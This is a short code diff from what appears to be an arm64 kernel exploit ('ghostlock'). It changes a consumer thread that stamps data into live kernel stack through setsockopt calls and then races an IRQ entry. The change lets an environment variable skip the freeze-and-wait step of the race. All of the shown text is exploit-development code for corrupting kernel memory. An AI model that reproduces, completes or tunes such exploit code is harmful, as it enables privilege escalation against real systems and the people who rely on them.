@@ -760,14 +760,18 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       /* let the stamper re-plant with this fire's hypothesis, then
        * freeze the copy so the walk reads one consistent field set */
       usleep(10000);
-      atomic_store(&slide_stamp_halted, 0);
-      atomic_store(&slide_stamp_hold, 1);
+      if (!getenv("GHOSTLOCK_NOFREEZE")) {
+        atomic_store(&slide_stamp_halted, 0);
+        atomic_store(&slide_stamp_hold, 1);
+      }
       /* Do NOT sleep here: the stamped region is live kernel stack and an
        * EL0 IRQ entry overwrites it. Wait only until the stamper has
        * observed hold (it sets the flag after its last setsockopt
        * returned), then fire immediately. */
-      for (int w = 0; w < 4000000 && !atomic_load(&slide_stamp_halted); w++) {
-        __asm__ volatile("yield" ::: "memory");
+      if (!getenv("GHOSTLOCK_NOFREEZE")) {
+        for (int w = 0; w < 4000000 && !atomic_load(&slide_stamp_halted); w++) {
+          __asm__ volatile("yield" ::: "memory");
+        }
       }
       int calls = atomic_load(&slide_consume_calls);
       atomic_store(&slide_consume_calls, calls + 1);
